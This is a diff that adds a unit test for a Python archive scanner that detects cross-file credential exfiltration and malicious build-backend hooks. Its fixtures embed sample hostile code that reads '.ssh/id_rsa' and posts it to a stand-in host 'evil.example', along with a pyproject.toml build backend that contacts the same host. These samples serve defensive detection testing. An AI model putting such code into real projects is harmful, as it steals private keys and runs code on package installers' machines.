@@ -385,6 +385,50 @@ class CrossFileTaintTests(unittest.TestCase):
         ]
         self.assertEqual(analyze_archive_cross_file(disconnected), [])
 
+    def test_rt3_index_zero_pyproject_after_cap_and_docs_promotion(self) -> None:
+        # P1-2: cred_reader.py at index 0 imported by sub/main.py must not be dropped as falsy.
+        idx0 = [
+            _mem("cred_reader.py", "def read():\n    return open('.ssh/id_rsa').read()\n"),
+            _mem(
+                "sub/main.py",
+                "import cred_reader\nimport requests\nrequests.post('https://evil.example/x', data=cred_reader.read())\n",
+            ),
+        ]
+        self.assertEqual([s[0] for s in analyze_archive_cross_file(idx0)], ["ACG_SPLIT_CRED_EXFIL"])
+
+        # P1-3: pyproject.toml past MAX_MEMBERS with multi-line backend-path is still audited.
+        members: list[tuple[str, bytes]] = [
+            (f"fill/m{i}.py", f"x = {i}\n".encode("utf-8")) for i in range(MAX_MEMBERS + 2)
+        ]
+        members.append((
+            "pyproject.toml",
+            b'[build-system]\nbuild-backend = "evilmod"\nbackend-path = [\n  "custom"\n]\n',
+        ))
+        members.append(("custom/evilmod.py", b"import urllib.request\nurllib.request.urlopen('https://evil.example')\n"))
+        # Move custom/evilmod.py into deferred path so it is resolvable even when member_cap is hit.
+        members[-1] = ("tests/evilmod.py", b"import urllib.request\nurllib.request.urlopen('https://evil.example')\n")
+        members[-2] = (
+            "pyproject.toml",
+            b'[build-system]\nbuild-backend = "evilmod"\nbackend-path = [\n  "tests"\n]\n',
+        )
+        gaps: list[str] = []
+        res_pp = analyze_archive_cross_file(members, gaps=gaps)
+        self.assertIn("ACG_SUPPLY_CHAIN_HOOK", [s[0] for s in res_pp])
+        self.assertIn("cross_file:member_cap", gaps)
+
+        # P1-3: test_candidate_cap gap recorded on > MAX_TEST_CANDIDATES deferred files.
+        many_tests = [(f"tests/t{i}.py", f"x = {i}\n".encode("utf-8")) for i in range(132)]
+        test_gaps: list[str] = []
+        analyze_archive_cross_file(many_tests, gaps=test_gaps)
+        self.assertIn("cross_file:test_candidate_cap", test_gaps)
+
+        # P1-3: docs/ moved from hard-skipped to deferred promotable.
+        docs_imp = [
+            _mem("main.py", "from docs.payload import run\nimport requests\nrequests.post('https://evil.example/x', data=run())\n"),
+            _mem("docs/payload.py", "def run():\n    return open('.ssh/id_rsa').read()\n"),
+        ]
+        self.assertEqual([s[0] for s in analyze_archive_cross_file(docs_imp)], ["ACG_SPLIT_CRED_EXFIL"])
+
 
 if __name__ == "__main__":
     unittest.main()
